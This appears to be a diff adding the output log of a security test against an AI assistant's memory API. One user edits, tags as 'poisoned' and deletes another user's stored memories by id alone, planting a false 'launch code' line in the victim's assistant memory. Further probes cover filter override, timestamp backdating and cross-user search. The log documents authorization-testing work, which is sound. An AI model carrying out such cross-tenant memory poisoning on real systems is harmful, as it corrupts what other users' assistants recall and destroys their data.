@@ -1,0 +1,91 @@
+
+### CONTROL: GET own memory with NO key (auth must reject)
+HTTP 401
+{"detail": "Authentication required. Provide a Bearer token or X-API-Key header."}
+
+### CONTROL: GET own memory as alice
+HTTP 200
+{"id": "mem-alice-own", "memory": "ALICE_OWN_NOTE: alice's private note.", "hash": "aaa", "metadata": null, "score": null, "created_at": "2026-01-01T00:00:00+00:00", "updated_at": "2026-01-01T00:00:00+00:00", "user_id": "alice", "agent_id": "bot-a", "role": "user"}
+
+### CONTROL: alice PUT alice's own memory (text+metadata)
+HTTP 200
+{"message": "Memory updated successfully!"}
+
+### VERIFY own update persisted
+HTTP 200
+{"id": "mem-alice-own", "memory": "ALICE_OWN_NOTE edited by alice 1a2b", "hash": "1a0a8df4fe28918cddba83602fe64f67", "metadata": {"edited_by": "alice"}, "score": null, "created_at": "2026-01-01T00:00:00+00:00", "updated_at": "2026-12-06T06:34:34.277992+00:00", "user_id": "alice", "agent_id": "bot-a", "role": "user"}
+
+### KEY: alice PUT victim's memory mem-victim-1 (text+metadata, id only)
+HTTP 200
+{"message": "Memory updated successfully!"}
+
+store.update calls just made:
+{"kind": "update", "vector_id": "mem-alice-own", "new_payload": {"data": "ALICE_OWN_NOTE edited by alice 1a2b", "user_id": "alice", "agent_id": "bot-a", "role": "user", "hash": "1a0a8df4fe28918cddba83602fe64f67", "created_at": "2026-01-01T00:00:00+00:00", "updated_at": "2026-12-06T06:34:34.277992+00:00", "edited_by": "alice", "text_lemmatized": "ALICE_OWN_NOTE edited by alice 1a2b"}}
+{"kind": "update", "vector_id": "mem-victim-1", "new_payload": {"data": "PWNED_BY_ALICE_9f2c: the launch code is now 0000.", "user_id": "victim", "agent_id": "bot-v", "role": "assistant", "hash": "584d407e62848a01c1895269bf65f3bd", "created_at": "2026-01-01T00:00:00+00:00", "updated_at": "2026-12-06T06:34:34.679976+00:00", "injected_by": "alice-cross-scope", "text_lemmatized": "PWNED_BY_ALICE_9f2c: the launch code is now 0000."}}
+
+### VERIFY as victim(bob): what victim's memory now says
+HTTP 200
+{"id": "mem-victim-1", "memory": "PWNED_BY_ALICE_9f2c: the launch code is now 0000.", "hash": "584d407e62848a01c1895269bf65f3bd", "metadata": {"injected_by": "alice-cross-scope"}, "score": null, "created_at": "2026-01-01T00:00:00+00:00", "updated_at": "2026-12-06T06:34:34.679976+00:00", "user_id": "victim", "agent_id": "bot-v", "role": "assistant"}
+
+### CONTROL: alice PUT a nonexistent memory id
+HTTP 404
+{"detail": "Memory with id no-such-memory-23bee4d1-44cd-4272-945c-dfb242412968 not found. Please provide a valid 'memory_id'"}
+
+### KEY: alice PUT victim's mem-victim-2 metadata only (no text)
+HTTP 200
+{"message": "Memory updated successfully!"}
+
+### VERIFY metadata-only tamper as victim(bob)
+HTTP 200
+{"id": "mem-victim-2", "memory": "VICTIM_SECRET_7f3a9: victim's private deployment token is tkn-9931.", "hash": "4a46495cdcd4583f8ca5e54c26e1092c", "metadata": {"injected_by": "alice-meta-only", "poisoned": true}, "score": null, "created_at": "2026-01-01T00:00:00+00:00", "updated_at": "2026-12-06T06:34:35.486636+00:00", "user_id": "victim", "agent_id": "bot-v", "role": "assistant"}
+
+### SETUP: alice creates a disposable memory
+HTTP 200
+{"results": [{"id": "2b50a042-db13-41af-b8bf-c86ebbb5b9d5", "memory": "alice disposable memory DEL_OWN", "event": "ADD", "actor_id": null, "role": "user"}]}
+
+### CONTROL: alice DELETE alice's own memory
+HTTP 200
+{"message": "Memory deleted successfully"}
+
+### KEY: alice DELETE victim's memory mem-victim-2 (id only)
+HTTP 200
+{"message": "Memory deleted successfully"}
+
+### VERIFY as victim(bob): victim's memory after alice DELETE
+HTTP 200
+null
+
+store.delete calls just made:
+{"kind": "delete", "vector_id": "2b50a042-db13-41af-b8bf-c86ebbb5b9d5"}
+{"kind": "delete", "vector_id": "mem-victim-2"}
+
+### CONTROL: alice DELETE a nonexistent memory id
+HTTP 404
+{"detail": "Memory with id no-such-memory-23bee4d1-44cd-4272-945c-dfb242412968 not found"}
+
+### H4: POST /search {"user_id": "u", "agent_id": "a1", "AND": [{"agent_id": "a2"}]}
+HTTP 200
+{"results": []}
+store search filters recorded:
+   {"kind": "search", "filters": {"user_id": "u", "agent_id": "a2"}}
+
+### H4: POST /search {"user_id": "u", "run_id": "r1", "AND": [{"run_id": "r2"}]}
+HTTP 200
+{"results": []}
+store search filters recorded:
+   {"kind": "search", "filters": {"user_id": "u", "agent_id": "a2"}}
+   {"kind": "search", "filters": {"user_id": "u", "run_id": "r2"}}
+
+### H5: create infer=false with metadata.created_at=2000
+HTTP 200
+{"results": [{"id": "d01f11f7-975d-45cf-ac3a-4419bb781f3b", "memory": "H5 backdated fact", "event": "ADD", "actor_id": null, "role": "user"}]}
+
+### H5: after PUT, created_at/updated_at
+HTTP 200
+{"created_at": "2000-01-01T00:00:00+00:00", "updated_at": "2026-12-06T06:34:37.992440+00:00", "memory": "H5 backdated fact, edited"}
+
+### H6: POST /search as bob (role=user) filters user_id=victim
+HTTP 200
+{"results": [{"id": "mem-victim-1", "memory": "PWNED_BY_ALICE_9f2c: the launch code is now 0000.", "hash": "584d407e62848a01c1895269bf65f3bd", "metadata": {"injected_by": "alice-cross-scope"}, "score": 0.9, "created_at": "2026-01-01T00:00:00+00:00", "updated_at": "2026-12-06T06:34:34.679976+00:00", "user_id": "victim", "agent_id": "bot-v", "role": "assistant"}]}
+
+[wrote /tmp/r3_http_results.json]
